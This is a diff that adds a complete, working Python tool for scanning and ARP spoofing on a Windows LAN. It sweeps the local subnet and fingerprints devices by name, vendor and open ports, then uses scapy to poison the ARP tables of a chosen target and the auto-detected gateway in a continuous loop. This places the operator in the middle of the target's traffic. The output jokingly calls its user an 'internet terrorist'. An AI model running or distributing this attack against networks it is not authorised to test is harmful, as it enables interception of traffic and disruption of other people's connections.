@@ -1,0 +1,345 @@
+import os
+import socket
+import subprocess
+import re
+import time
+import argparse
+import concurrent.futures
+import requests
+import scapy.all as scapy
+from colorama import Fore, init
+
+init(autoreset=True)
+
+BANNER = r"""
+ _   _         _   _ ____       _   
+| \ | | ___   | \ | |___ \     | |_ 
+|  \| |/ _ \  |  \| | __) |    | __|
+| . ` | (_) | | . ` ||__ <     | |_ 
+| |\  |\___/  | |\  |___) |     \__|
+|_| \_|\___/  |_| \_|____/  ___ \__|
+                           |___|    
+"""
+
+
+def show_banner():
+    if os.name == "nt":
+        os.system("color a")
+    print(BANNER)
+
+
+def get_local_ip():
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        s.connect(("8.8.8.8", 80))
+        return s.getsockname()[0]
+    finally:
+        s.close()
+
+
+def get_default_gateway(subnet=None):
+    """Detects the IPv4 default gateway automatically."""
+    ip_regex = re.compile(r"\b(?:\d{1,3}\.){3}\d{1,3}\b")
+
+    if os.name == "nt":
+        try:
+            output = subprocess.check_output(
+                ["route", "print", "0.0.0.0"],
+                text=True,
+                encoding="cp850",
+                errors="ignore",
+                timeout=3.0,
+            )
+            for line in output.splitlines():
+                line = line.strip()
+                if line.startswith("0.0.0.0"):
+                    candidates = ip_regex.findall(line)
+                    # Format is typically: Network Destination | Netmask | Gateway | Interface | Metric
+                    if len(candidates) >= 3 and candidates[2] != "0.0.0.0":
+                        return candidates[2]
+        except Exception:
+            pass
+
+        try:
+            output = subprocess.check_output(
+                ["ipconfig"],
+                text=True,
+                encoding="cp850",
+                errors="ignore",
+                timeout=3.0,
+            )
+            for line in output.splitlines():
+                if "gateway" in line.lower() or "yhdyskäytävä" in line.lower():
+                    candidates = ip_regex.findall(line)
+                    if candidates:
+                        return candidates[0]
+        except Exception:
+            pass
+
+    try:
+        gw = scapy.conf.route.route("0.0.0.0/0")[2]
+        if gw and gw != "0.0.0.0":
+            return gw
+    except Exception:
+        pass
+
+    return f"{subnet}1" if subnet else None
+
+
+def detect_interface(local_ip):
+    """Detects the network interface matching local_ip, falling back to Scapy default."""
+    try:
+        if hasattr(scapy, "get_windows_if_list"):
+            for iface in scapy.get_windows_if_list():
+                ips = iface.get("ips") or []
+                if local_ip in ips:
+                    name = iface.get("name") or iface.get("description")
+                    if name:
+                        return name
+    except Exception:
+        pass
+
+    try:
+        default_iface = scapy.conf.iface
+        if isinstance(default_iface, str):
+            return default_iface
+        return getattr(default_iface, "name", None) or str(default_iface)
+    except Exception:
+        return None
+
+
+def ping_host(ip):
+    subprocess.run(
+        ["ping", "-n", "1", "-w", "150", ip],
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+    )
+
+
+def read_arp_table(subnet):
+    output = subprocess.check_output(
+        ["arp", "-a"], text=True, encoding="cp850", errors="ignore"
+    )
+    devices = []
+    pattern = re.compile(rf"({re.escape(subnet)}\d+)\s+([0-9a-fA-F-]{{17}})\s+(\w+)")
+    for line in output.splitlines():
+        match = pattern.search(line)
+        if match:
+            ip, mac, _ = match.groups()
+            if not ip.endswith(".255"):
+                devices.append((ip, mac.upper()))
+    return devices
+
+
+def get_netbios_name(ip):
+    try:
+        output = subprocess.check_output(
+            ["nbtstat", "-A", ip],
+            text=True,
+            encoding="cp850",
+            errors="ignore",
+            timeout=1.0,
+        )
+        for line in output.splitlines():
+            if "<00>" in line and "UNIQUE" in line:
+                return line.split()[0].strip()
+    except Exception:
+        pass
+    return None
+
+
+def get_mdns_name(ip):
+    """Sends a direct reverse mDNS PTR query on port 5353."""
+    try:
+        parts = ip.split(".")
+        reversed_ip = f"{parts[3]}.{parts[2]}.{parts[1]}.{parts[0]}.in-addr.arpa"
+
+        packet = b"\x00\x00\x00\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+        for part in reversed_ip.split("."):
+            packet += bytes([len(part)]) + part.encode("ascii")
+        packet += b"\x00\x00\x0c\x00\x01"
+
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+            s.settimeout(0.4)
+            s.sendto(packet, (ip, 5353))
+            response, _ = s.recvfrom(1024)
+            tokens = re.findall(rb"[a-zA-Z0-9-]{2,}", response)
+            for token in tokens:
+                word = token.decode("ascii", errors="ignore")
+                if word.lower() not in ("in-addr", "arpa", "local"):
+                    return word
+    except Exception:
+        pass
+    return None
+
+
+def get_vendor(mac):
+    """Fetches the device vendor from an online MAC lookup API."""
+    if mac[1] in ("2", "6", "A", "E"):
+        return "Mobile/Tablet (Randomized MAC)"
+    try:
+        response = requests.get(f"https://api.maclookup.app/v2/macs/{mac}", timeout=2.0)
+        if response.status_code == 200:
+            data = response.json()
+            if data.get("company"):
+                return data["company"]
+    except Exception:
+        pass
+    return "Unknown device"
+
+
+def check_ports(ip):
+    """Checks common TCP ports quickly."""
+    ports = {
+        53: "DNS",
+        80: "Web",
+        443: "HTTPS",
+        445: "SMB",
+        22: "SSH",
+        9100: "Printer",
+    }
+    open_ports = []
+    for port, name in ports.items():
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.settimeout(0.2)
+            if s.connect_ex((ip, port)) == 0:
+                open_ports.append(f"{port}/{name}")
+    return ", ".join(open_ports)
+
+
+def identify_device(info):
+    ip, mac = info
+    name = get_mdns_name(ip)
+    if not name:
+        try:
+            name = socket.gethostbyaddr(ip)[0]
+        except Exception:
+            name = get_netbios_name(ip)
+
+    vendor = get_vendor(mac)
+    ports = check_ports(ip)
+    description = f"{name} ({vendor})" if name else vendor
+    return (ip, mac, description, ports)
+
+
+def run_scanner(local_ip):
+    parts = local_ip.split(".")
+    subnet = f"{parts[0]}.{parts[1]}.{parts[2]}."
+
+    print(f"MY IP: {local_ip}")
+    print("1/2 TICKLING HOSTS...")
+    ip_list = [f"{subnet}{i}" for i in range(1, 255)]
+    with concurrent.futures.ThreadPoolExecutor(max_workers=60) as executor:
+        executor.map(ping_host, ip_list)
+
+    devices = read_arp_table(subnet)
+
+    print("2/2 FINDING DEVICES SO YOU CAN BE AN INTERNET TERRORIST...\n")
+    with concurrent.futures.ThreadPoolExecutor(max_workers=15) as executor:
+        results = list(executor.map(identify_device, devices))
+
+    print(f"{'IP Address':<15} {'MAC Address':<19} {'Name / Vendor':<38} {'Open Ports'}")
+    print("-" * 94)
+
+    for ip, mac, description, ports in results:
+        display_description = f"{description} [THIS HOST]" if ip == local_ip else description
+        print(f"{ip:<15} {mac:<19} {display_description[:37]:<38} {ports}")
+
+    print()
+    return subnet
+
+
+class ArpSpoofer:
+    def __init__(self, target_ip, spoof_ip, interface):
+        self.target_ip = target_ip
+        self.spoof_ip = spoof_ip
+        self.interface = interface
+
+    def get_mac(self, ip):
+        request = scapy.ARP(pdst=ip)
+        broadcast = scapy.Ether(dst="ff:ff:ff:ff:ff:ff")
+        final_packet = broadcast / request
+        answer = scapy.srp(final_packet, iface=self.interface, timeout=2, verbose=False)[0]
+        return answer[0][1].hwsrc
+
+    def spoof(self, target, spoofed):
+        mac = self.get_mac(target)
+        packet = scapy.Ether(dst=mac) / scapy.ARP(
+            op=2, hwdst=mac, pdst=target, psrc=spoofed
+        )
+        scapy.sendp(packet, iface=self.interface, verbose=False)
+        print(Fore.YELLOW + f"[+] Spoofing {target} pretending to be {spoofed}")
+
+    def restore(self, dest_ip, source_ip):
+        dest_mac = self.get_mac(dest_ip)
+        source_mac = self.get_mac(source_ip)
+        packet = scapy.Ether(dst=dest_mac) / scapy.ARP(
+            op=2, pdst=dest_ip, hwdst=dest_mac, psrc=source_ip, hwsrc=source_mac
+        )
+        scapy.sendp(packet, iface=self.interface, verbose=False)
+        print(Fore.GREEN + f"[+] Restoring {dest_ip} to its original state.")
+
+    def run(self):
+        try:
+            target_mac = self.get_mac(self.target_ip)
+            spoof_mac = self.get_mac(self.spoof_ip)
+            while True:
+                self._send_spoof(self.target_ip, target_mac, self.spoof_ip)
+                self._send_spoof(self.spoof_ip, spoof_mac, self.target_ip)
+                time.sleep(2)
+        except KeyboardInterrupt:
+            print(Fore.RED + "\n[!] Detected CTRL+C. Restoring ARP tables... Please wait.")
+            self.restore(self.target_ip, self.spoof_ip)
+            self.restore(self.spoof_ip, self.target_ip)
+            print(Fore.GREEN + "[+] ARP tables restored.")
+
+    def _send_spoof(self, target_ip, target_mac, spoof_ip):
+        packet = scapy.Ether(dst=target_mac) / scapy.ARP(
+            op=2, hwdst=target_mac, pdst=target_ip, psrc=spoof_ip
+        )
+        scapy.sendp(packet, iface=self.interface, verbose=False)
+        print(Fore.YELLOW + f"[+] Spoofing {target_ip} pretending to be {spoof_ip}")
+
+
+def main():
+    show_banner()
+
+    parser = argparse.ArgumentParser(description="Network Scanner + ARP Spoofing Tool")
+    parser.add_argument("-t", "--target", required=False, default=None, help="Target IP or subnet prefix")
+    parser.add_argument("-s", "--spoof", required=False, default=None, help="Spoofed IP address (auto-detected gateway if omitted)")
+    parser.add_argument("-i", "--interface", required=False, default=None, help="Network interface name (auto-detected if omitted)")
+    args = parser.parse_args()
+
+    local_ip = get_local_ip()
+    interface = args.interface or detect_interface(local_ip)
+    print(f"Interface: {interface}\n")
+
+    subnet = run_scanner(local_ip)
+
+    if args.target is None:
+        last_octets = input("LAST DIGITS OF IP ADDRESS: ").strip()
+        target_ip = f"{subnet}{last_octets}"
+    elif args.target.endswith("."):
+        last_octets = input("LAST DIGITS OF IP ADDRESS: ").strip()
+        target_ip = f"{args.target}{last_octets}"
+    else:
+        target_ip = args.target
+
+    spoof_ip = args.spoof or get_default_gateway(subnet)
+    print(f"Default Gateway / Spoof IP: {spoof_ip}")
+    print(f'Command: NoN3t.exe -t {target_ip} -s {spoof_ip} -i "{interface}"\n')
+
+    spoofer = ArpSpoofer(
+        target_ip=target_ip,
+        spoof_ip=spoof_ip,
+        interface=interface,
+    )
+    spoofer.run()
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except Exception as e:
+        print(f"\n[ERROR] {e}")
+        input("Press Enter to exit...")
